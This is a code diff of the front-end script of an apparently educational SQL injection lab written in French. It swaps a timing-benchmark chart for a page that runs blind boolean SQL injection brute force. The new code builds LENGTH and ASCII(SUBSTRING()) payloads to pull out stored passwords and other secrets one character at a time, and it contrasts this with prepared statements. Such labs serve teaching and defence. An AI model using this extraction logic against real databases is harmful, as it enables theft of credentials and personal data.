@@ -4,11 +4,6 @@
     const csrfMeta = document.querySelector('meta[name="csrf-token"]');
     const csrfToken = csrfMeta ? csrfMeta.getAttribute('content') || '' : '';
 
-    window.addEventListener('sqli-lab-theme-change', () => {
-        const chart = window.__sqliTimingChart;
-        if (chart) drawTimingChart(chart.canvas, chart.series);
-    });
-
     function esc(value) {
         return String(value ?? '')
             .replace(/&/g, '&amp;')
@@ -360,161 +355,288 @@
         }
     }
 
-    // Page Observatoire Blind
+    // Page Brute Force Blind Booléenne
     if (document.body.dataset.page === 'observatory') {
         initObservatoryPage();
     }
 
     function initObservatoryPage() {
-        const btnBool = document.getElementById('btn-run-bool-matrix');
-        const boolBox = document.getElementById('bool-matrix-box');
-        const btnBench = document.getElementById('btn-run-time-bench');
-        const benchRuns = document.getElementById('bench-runs');
-        const benchSummary = document.getElementById('time-bench-summary');
-        const canvas = document.getElementById('time-chart');
+        const form = document.getElementById('bf-form');
+        if (!form) return;
 
-        btnBool.addEventListener('click', async () => {
-            btnBool.disabled = true;
-            boolBox.innerHTML = '<div class="muted">Exécution des 6 sondes booléennes en cours...</div>';
-            try {
-                const data = await apiPost('/api/observatory.php', { action: 'boolean_matrix' });
-                const rows = (data.matrix || []).map((row) => `
-                    <tr>
-                        <td><strong>${esc(row.label)}</strong><br><code>${esc(row.query)}</code></td>
-                        <td><span class="badge ${row.vulnerable.found ? 'badge-sec' : 'badge-vuln'}">${esc(row.vulnerable.message)}</span></td>
-                        <td><span class="badge ${row.secure.found ? 'badge-sec' : 'badge-info'}">${esc(row.secure.message)}</span></td>
-                        <td>${row.vulnerable.exploited ? '<span class="badge badge-vuln">Inférence possible</span>' : '<span class="badge badge-sec">Cohérent</span>'}</td>
+        const targetSel = document.getElementById('bf-target');
+        const algoSel = document.getElementById('bf-algorithm');
+        const modeSel = document.getElementById('bf-mode');
+        const btnStart = document.getElementById('btn-bf-start');
+        const btnStop = document.getElementById('btn-bf-stop');
+
+        const kpiStatus = document.getElementById('bf-kpi-status');
+        const kpiRequests = document.getElementById('bf-kpi-requests');
+        const kpiLength = document.getElementById('bf-kpi-length');
+        const kpiTime = document.getElementById('bf-kpi-time');
+
+        const progressBadge = document.getElementById('bf-progress-badge');
+        const progressBar = document.getElementById('bf-progress-bar');
+        const secretOutput = document.getElementById('bf-secret-output');
+        const currentPayloadBox = document.getElementById('bf-current-payload');
+        const verdictBox = document.getElementById('bf-verdict-box');
+        const logCount = document.getElementById('bf-log-count');
+        const logBox = document.getElementById('bf-log-box');
+
+        const TARGETS = {
+            db_name: {
+                label: 'DATABASE()',
+                expr: 'DATABASE()',
+            },
+            admin_pass: {
+                label: 'users_vuln.password (admin)',
+                expr: "(SELECT password FROM users_vuln WHERE username='admin' LIMIT 1)",
+            },
+            sara_pass: {
+                label: 'users_vuln.password (sara)',
+                expr: "(SELECT password FROM users_vuln WHERE username='sara' LIMIT 1)",
+            },
+            student_email: {
+                label: 'students.email (id=1)',
+                expr: '(SELECT email FROM students WHERE id=1 LIMIT 1)',
+            },
+            protected_users_secure: {
+                label: 'users_secure.password_hash (admin)',
+                expr: "(SELECT password_hash FROM users_secure WHERE username='admin' LIMIT 1)",
+            },
+        };
+
+        const ALPHABET = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789!@#$%^&*()-_+=.@';
+
+        let running = false;
+        let stopRequested = false;
+
+        btnStop.addEventListener('click', () => {
+            if (!running) return;
+            stopRequested = true;
+            kpiStatus.textContent = 'Arrêt...';
+            btnStop.disabled = true;
+        });
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            if (running) return;
+            await runBruteForce();
+        });
+
+        async function runBruteForce() {
+            const targetKey = targetSel.value;
+            const target = TARGETS[targetKey] || TARGETS.admin_pass;
+            const algorithm = algoSel.value;
+            const mode = modeSel.value;
+
+            running = true;
+            stopRequested = false;
+            btnStart.disabled = true;
+            btnStop.disabled = false;
+            targetSel.disabled = true;
+            algoSel.disabled = true;
+            modeSel.disabled = true;
+
+            let reqCount = 0;
+            const tStart = performance.now();
+            const logs = [];
+            let detectedLength = 0;
+            let chars = [];
+
+            kpiStatus.textContent = 'Longueur...';
+            kpiRequests.textContent = '0';
+            kpiLength.textContent = '—';
+            kpiTime.textContent = '0.00 s';
+            progressBadge.textContent = '0 / ? caractères';
+            progressBar.style.width = '0%';
+            secretOutput.innerHTML = '<span class="muted">Recherche de la longueur exacte...</span>';
+            verdictBox.innerHTML = '';
+            logBox.innerHTML = '<div class="empty-state">Envoi des premières sondes...</div>';
+            logCount.textContent = '0 sonde';
+
+            function updateTimer() {
+                kpiTime.textContent = `${((performance.now() - tStart) / 1000).toFixed(2)} s`;
+            }
+
+            function renderSecretSlots(activePos, candidateChar) {
+                if (detectedLength <= 0) return;
+                const html = chars.map((ch, idx) => {
+                    if (ch !== null) {
+                        return `<span class="bf-char bf-char-hit">${esc(ch)}</span>`;
+                    }
+                    if (idx === activePos && candidateChar) {
+                        return `<span class="bf-char bf-char-cur">${esc(candidateChar)}</span>`;
+                    }
+                    return '<span class="bf-char bf-char-pending">_</span>';
+                }).join('');
+                secretOutput.innerHTML = html;
+            }
+
+            function pushLog(step, payload, res) {
+                logs.unshift({
+                    num: reqCount,
+                    step,
+                    payload,
+                    found: Boolean(res.found),
+                    message: res.message || '',
+                    duration: res.duration_ms ?? 0,
+                });
+                if (logs.length > 50) logs.pop();
+                logCount.textContent = `${reqCount} sonde${reqCount > 1 ? 's' : ''}`;
+
+                const rows = logs.map((l) => `
+                    <tr class="${l.found ? 'is-active-row' : ''}">
+                        <td><code>#${l.num}</code></td>
+                        <td class="small">${esc(l.step)}</td>
+                        <td><code>${esc(l.payload)}</code></td>
+                        <td><span class="badge ${l.found ? 'badge-sec' : 'badge-vuln'}">${l.found ? 'VRAI · Trouvé' : 'FAUX · Introuvable'}</span></td>
+                        <td class="muted small">${esc(l.duration)} ms</td>
                     </tr>
                 `).join('');
-                boolBox.innerHTML = `
+                logBox.innerHTML = `
                     <table class="data-table">
-                        <thead><tr><th>Sonde</th><th>Réponse Vulnérable</th><th>Réponse Sécurisée</th><th>Constat</th></tr></thead>
+                        <thead><tr><th>#</th><th>Étape</th><th>Payload injecté</th><th>Oracle</th><th>Latence</th></tr></thead>
                         <tbody>${rows}</tbody>
                     </table>
                 `;
-            } catch {
-                boolBox.innerHTML = '<div class="callout callout-vuln">Erreur lors de la matrice booléenne.</div>';
-            } finally {
-                btnBool.disabled = false;
             }
-        });
 
-        btnBench.addEventListener('click', async () => {
-            btnBench.disabled = true;
-            benchSummary.innerHTML = '<div class="muted">Chronométrage réel en cours (inclut SLEEP(1) répété sur MySQL)...</div>';
+            async function sendProbe(step, payload) {
+                reqCount += 1;
+                kpiRequests.textContent = String(reqCount);
+                currentPayloadBox.innerHTML = `<code>${esc(payload)}</code>`;
+                updateTimer();
+
+                const res = await apiPost('/api/observatory.php', {
+                    action: 'blind_probe',
+                    mode,
+                    query: payload,
+                });
+                updateTimer();
+                pushLog(step, payload, res);
+                return res;
+            }
+
             try {
-                const runs = Number(benchRuns.value || 3);
-                const data = await apiPost('/api/observatory.php', { action: 'time_benchmark', runs });
-                drawTimingChart(canvas, data.series || []);
-                const rows = (data.series || []).map((s) => `
-                    <tr>
-                        <td><strong>${esc(s.label)}</strong><br><code>${esc(s.query)}</code></td>
-                        <td>${esc(s.min_ms)} ms</td>
-                        <td><strong>${esc(s.avg_ms)} ms</strong></td>
-                        <td>${esc(s.max_ms)} ms</td>
-                        <td><code>${esc((s.runs_ms || []).join(' ms, '))} ms</code></td>
-                    </tr>
-                `).join('');
-                benchSummary.innerHTML = `
-                    <table class="data-table">
-                        <thead><tr><th>Série mesurée</th><th>Min</th><th>Moyenne</th><th>Max</th><th>Mesures individuelles</th></tr></thead>
-                        <tbody>${rows}</tbody>
-                    </table>
-                `;
+                // Phase 1 : Détection de la longueur (1..32)
+                for (let len = 1; len <= 32; len++) {
+                    if (stopRequested) break;
+                    const payload = `' OR LENGTH(${target.expr})=${len} -- `;
+                    const res = await sendProbe(`Longueur = ${len}`, payload);
+                    if (res.found) {
+                        detectedLength = len;
+                        break;
+                    }
+                }
+
+                if (stopRequested) {
+                    kpiStatus.textContent = 'Interrompu';
+                    verdictBox.innerHTML = '<div class="callout small">Attaque arrêtée par l\'utilisateur.</div>';
+                    return;
+                }
+
+                if (detectedLength === 0) {
+                    kpiStatus.textContent = 'Bloqué';
+                    secretOutput.innerHTML = '<span class="text-emerald">Aucune donnée extraite</span>';
+                    if (mode === 'secure') {
+                        verdictBox.innerHTML = `<div class="callout callout-sec small"><strong>Attaque neutralisée par PDO::prepare() :</strong> les 32 sondes de longueur ont retourné « Produit introuvable » car l'injection est traitée comme texte littéral.</div>`;
+                    } else if (targetKey === 'protected_users_secure') {
+                        verdictBox.innerHTML = `<div class="callout callout-sec small"><strong>Bloqué par moindre privilège MySQL :</strong> même en mode vulnérable, <code>sqli_vuln</code> n'a pas accès en lecture à <code>users_secure</code>.</div>`;
+                    } else {
+                        verdictBox.innerHTML = `<div class="callout callout-vuln small">Longueur introuvable entre 1 et 32 caractères.</div>`;
+                    }
+                    return;
+                }
+
+                kpiLength.textContent = `${detectedLength} car.`;
+                kpiStatus.textContent = 'Extraction...';
+                chars = Array(detectedLength).fill(null);
+                progressBadge.textContent = `0 / ${detectedLength} caractères`;
+                renderSecretSlots(0, '');
+
+                // Phase 2 : Extraction caractère par caractère
+                for (let pos = 1; pos <= detectedLength; pos++) {
+                    if (stopRequested) break;
+                    let foundChar = null;
+
+                    if (algorithm === 'binary') {
+                        let low = 32;
+                        let high = 126;
+                        while (low < high && !stopRequested) {
+                            const mid = Math.floor((low + high) / 2);
+                            renderSecretSlots(pos - 1, String.fromCharCode(mid));
+                            const payload = `' OR ASCII(SUBSTRING(${target.expr},${pos},1))>${mid} -- `;
+                            const res = await sendProbe(`Pos ${pos} (> ${mid})`, payload);
+                            if (res.found) {
+                                low = mid + 1;
+                            } else {
+                                high = mid;
+                            }
+                        }
+                        if (!stopRequested) {
+                            foundChar = String.fromCharCode(low);
+                        }
+                    } else {
+                        for (let i = 0; i < ALPHABET.length; i++) {
+                            if (stopRequested) break;
+                            const candidate = ALPHABET[i];
+                            const code = candidate.charCodeAt(0);
+                            renderSecretSlots(pos - 1, candidate);
+                            const payload = `' OR ASCII(SUBSTRING(${target.expr},${pos},1))=${code} -- `;
+                            const res = await sendProbe(`Pos ${pos} ('${candidate}')`, payload);
+                            if (res.found) {
+                                foundChar = candidate;
+                                break;
+                            }
+                        }
+                        if (!foundChar && !stopRequested) {
+                            for (let code = 32; code <= 126; code++) {
+                                if (stopRequested) break;
+                                const candidate = String.fromCharCode(code);
+                                if (ALPHABET.includes(candidate)) continue;
+                                renderSecretSlots(pos - 1, candidate);
+                                const payload = `' OR ASCII(SUBSTRING(${target.expr},${pos},1))=${code} -- `;
+                                const res = await sendProbe(`Pos ${pos} (ASCII ${code})`, payload);
+                                if (res.found) {
+                                    foundChar = candidate;
+                                    break;
+                                }
+                            }
+                        }
+                    }
+
+                    if (stopRequested) break;
+
+                    chars[pos - 1] = foundChar ?? '?';
+                    const pct = Math.round((pos / detectedLength) * 100);
+                    progressBar.style.width = `${pct}%`;
+                    progressBadge.textContent = `${pos} / ${detectedLength} caractères`;
+                    renderSecretSlots(-1, '');
+                }
+
+                if (stopRequested) {
+                    kpiStatus.textContent = 'Interrompu';
+                    verdictBox.innerHTML = '<div class="callout small">Extraction interrompue en cours de route.</div>';
+                    return;
+                }
+
+                const finalSecret = chars.join('');
+                kpiStatus.textContent = 'Extrait !';
+                verdictBox.innerHTML = `<div class="callout callout-vuln small"><strong>Secret extrait en ${reqCount} requêtes :</strong> <code>${esc(finalSecret)}</code> (${esc(target.label)})</div>`;
             } catch {
-                benchSummary.innerHTML = '<div class="callout callout-vuln">Erreur lors du chronométrage temporel.</div>';
+                kpiStatus.textContent = 'Erreur';
+                verdictBox.innerHTML = '<div class="callout callout-vuln small">Erreur réseau ou serveur pendant le brute force.</div>';
             } finally {
-                btnBench.disabled = false;
+                running = false;
+                btnStart.disabled = false;
+                btnStop.disabled = true;
+                targetSel.disabled = false;
+                algoSel.disabled = false;
+                modeSel.disabled = false;
+                updateTimer();
             }
-        });
-    }
-
-    function drawTimingChart(canvas, series) {
-        if (!canvas || !canvas.getContext || series.length === 0) return;
-        window.__sqliTimingChart = { canvas, series };
-        const ctx = canvas.getContext('2d');
-        const themeStyles = getComputedStyle(document.documentElement);
-        const textColor = themeStyles.getPropertyValue('--text').trim();
-        const mutedColor = themeStyles.getPropertyValue('--muted').trim();
-        const amberColor = themeStyles.getPropertyValue('--amber').trim();
-        const w = canvas.width;
-        const h = canvas.height;
-        ctx.clearRect(0, 0, w, h);
-
-        const pad = { top: 28, right: 24, bottom: 56, left: 64 };
-        const plotW = w - pad.left - pad.right;
-        const plotH = h - pad.top - pad.bottom;
-
-        const maxVal = Math.max(1200, ...series.map((s) => Number(s.max_ms || s.avg_ms || 0) * 1.12));
-
-        // Grille horizontale
-        ctx.strokeStyle = 'rgba(148, 163, 184, 0.16)';
-        ctx.fillStyle = mutedColor;
-        ctx.font = '11px monospace';
-        ctx.lineWidth = 1;
-        for (let i = 0; i <= 4; i++) {
-            const val = (maxVal / 4) * i;
-            const y = pad.top + plotH - (val / maxVal) * plotH;
-            ctx.beginPath();
-            ctx.moveTo(pad.left, y);
-            ctx.lineTo(pad.left + plotW, y);
-            ctx.stroke();
-            ctx.fillText(`${Math.round(val)} ms`, 8, y + 4);
         }
-
-        // Ligne seuil 800ms
-        const threshY = pad.top + plotH - (800 / maxVal) * plotH;
-        ctx.save();
-        ctx.setLineDash([6, 4]);
-        ctx.strokeStyle = amberColor;
-        ctx.beginPath();
-        ctx.moveTo(pad.left, threshY);
-        ctx.lineTo(pad.left + plotW, threshY);
-        ctx.stroke();
-        ctx.fillStyle = amberColor;
-        ctx.fillText('Seuil détection SLEEP(1) ~ 800 ms', pad.left + 8, threshY - 6);
-        ctx.restore();
-
-        // Barres
-        const barSlot = plotW / series.length;
-        const barW = Math.min(86, barSlot * 0.52);
-
-        series.forEach((s, i) => {
-            const cx = pad.left + barSlot * i + barSlot / 2;
-            const avg = Number(s.avg_ms || 0);
-            const barH = (avg / maxVal) * plotH;
-            const x = cx - barW / 2;
-            const y = pad.top + plotH - barH;
-
-            const isDelayed = avg >= 800;
-            ctx.fillStyle = s.mode === 'secure'
-                ? 'rgba(52, 211, 153, 0.78)'
-                : (isDelayed ? 'rgba(251, 113, 133, 0.85)' : 'rgba(34, 211, 238, 0.75)');
-            ctx.fillRect(x, y, barW, barH);
-
-            // Points de mesure individuelle
-            ctx.fillStyle = textColor;
-            (s.runs_ms || []).forEach((runVal) => {
-                const ry = pad.top + plotH - (Number(runVal) / maxVal) * plotH;
-                ctx.beginPath();
-                ctx.arc(cx, ry, 3.2, 0, Math.PI * 2);
-                ctx.fill();
-            });
-
-            ctx.fillStyle = textColor;
-            ctx.font = 'bold 11px monospace';
-            ctx.textAlign = 'center';
-            ctx.fillText(`${avg.toFixed(1)} ms`, cx, y - 8);
-
-            ctx.fillStyle = mutedColor;
-            ctx.font = '11px sans-serif';
-            const shortLabel = s.id === 'baseline' ? 'Normal (vuln)'
-                : s.id === 'sleep_true' ? 'SLEEP(1) VRAI (vuln)'
-                : s.id === 'sleep_false' ? 'SLEEP(1) FAUX (vuln)'
-                : 'SLEEP(1) PDO (sécurisé)';
-            ctx.fillText(shortLabel, cx, pad.top + plotH + 22);
-        });
-        ctx.textAlign = 'left';
     }
 
     // Page Tests de régression
